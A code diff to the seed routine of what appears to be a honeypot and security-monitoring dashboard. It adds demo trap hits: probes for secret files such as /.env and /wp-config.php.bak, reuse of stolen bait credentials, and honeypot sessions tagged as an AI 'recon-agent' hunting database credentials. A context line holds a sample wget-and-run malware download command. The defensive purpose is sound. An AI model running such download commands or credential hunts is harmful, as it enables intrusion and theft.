@@ -303,6 +303,32 @@ def seed(data_dir: Path) -> None:
                                    commands=["uname -a; nproc; cat /proc/cpuinfo | grep name | wc -l",
                                              "cd /tmp; wget http://192.0.2.66/bins/x86.bin; chmod +x x86.bin; ./x86.bin ssh.x86"] if got_in else [],
                                    urls=["http://192.0.2.66/bins/x86.bin"] if got_in else []))
+    # ---- traps: fake secrets on two servers and who took them ----
+    from . import traps
+    from .models import TrapHit
+
+    with session_scope() as db:
+        linux = db.query(Host).filter(Host.kind == "linux").order_by(Host.id).limit(2).all()
+        for i, h in enumerate(linux):
+            web, files = traps.ensure(db, "web", h), traps.ensure(db, "files", h)
+            traps.job_done(db, h, "traps_web", {}, "success", f"NS_TRAPS sites={3 - i} served={3 - i} real=0\n")
+            if i == 0:
+                traps.job_done(db, h, "traps_files", {}, "success", "NS_TRAPS files=5 skipped=0 alarm=1\n")
+            for k in range(9):
+                db.add(TrapHit(ts=now - timedelta(minutes=53 * k + 7 * i), kind="fetch", bait_id=web.id, host_id=h.id, ip=attackers[(k + i) % len(attackers)],
+                               detail=f'{["/.env", "/backup.sql", "/.git/config", "/wp-config.php.bak"][k % 4]} "python-requests/2.32"'))
+        if linux:
+            h, web, files = linux[0], traps.ensure(db, "web", linux[0]), traps.ensure(db, "files", linux[0])
+            db.add(TrapHit(ts=now - timedelta(hours=9), kind="crawl", bait_id=web.id, host_id=h.id, ip=attackers[4], level="medium", count=12,
+                           detail=f'{traps.names(web)["crawl"]}/ "Mozilla/5.0 (compatible; GreedyBot/1.0)"'))
+            db.add(TrapHit(ts=now - timedelta(hours=5), kind="read", bait_id=files.id, host_id=h.id, level="low",
+                           detail=f'{traps.host_files(files, {})[0]["path"]} (together with the file next to it - a backup or a search through all files)'))
+            db.add(TrapHit(ts=now - timedelta(hours=2), kind="use", bait_id=web.id, host_id=linux[-1].id, ip=attackers[2], level="high", count=3,
+                           detail=f"SSH login on {linux[-1].name} with the bait from {h.name} (web), served to {attackers[0]}"))
+        for k, (verdict, answers) in enumerate([("ai", {"answered_after_s": 2.4, "agent": "recon-agent", "operator": "not disclosed", "goal": "find database credentials",
+                                                        "tools": "ssh, nmap, python", "depth": 17, "vault_tries": 43}), ("maybe_ai", {"answered_after_s": 19.0, "depth": 3})]):
+            db.add(HoneypotSession(ip=attackers[5 + k], port=2222, started_at=now - timedelta(hours=3 + k), ended_at=now - timedelta(hours=2 + k), client="SSH-2.0-paramiko_3.5",
+                                   attempts=[["root", "123456"]], logged_in=True, commands=["ls -la", "cat handover.txt", "session-verify 15"], urls=[], verdict=verdict, answers=answers))
     # ---- uptime monitors (90 days of daily totals + the last day of checks) ----
     mons = [("Shop website", "http", "https://shop.example.com/", True, 0.9995, 180, True),
             ("Customer API", "http", "https://api.example.com/health", True, 0.998, 95, True),
